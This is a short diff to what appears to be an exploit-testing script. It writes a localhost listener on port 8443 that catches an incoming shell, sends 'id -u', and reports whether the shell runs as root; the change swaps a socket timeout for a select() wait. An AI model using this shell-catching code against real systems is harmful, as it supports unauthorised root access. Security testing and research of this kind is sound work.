@@ -360,12 +360,17 @@ sudo -n pkill listen.py 2>/dev/null; sleep 1
 cat > /tmp/listen.py <<PY
 import socket, time
 srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+import select as _sel
 srv.bind(("127.0.0.1", 8443)); srv.listen(1); srv.settimeout(950)
 try:
-    c, a = srv.accept(); c.settimeout(1000)
+    c, a = srv.accept()
     c.sendall(b"id -u\n"); time.sleep(2)
-    d = c.recv(4096)
-    print("SHELL_ROOT_OK" if (b"\r0" in d or d.strip().endswith(b"0") or b"\n0" in d) else "SHELL_FAIL")
+    rlist, _, _ = _sel.select([c], [], [], 1200)
+    if rlist:
+        d = c.recv(4096)
+        print("SHELL_ROOT_OK" if (b"\r0" in d or d.strip().endswith(b"0") or b"\n0" in d) else "SHELL_FAIL")
+    else:
+        print("SHELL_FAIL: select_timeout_1200s")
     c.close()
 except Exception as e: print("SHELL_FAIL:", e)
 srv.close()
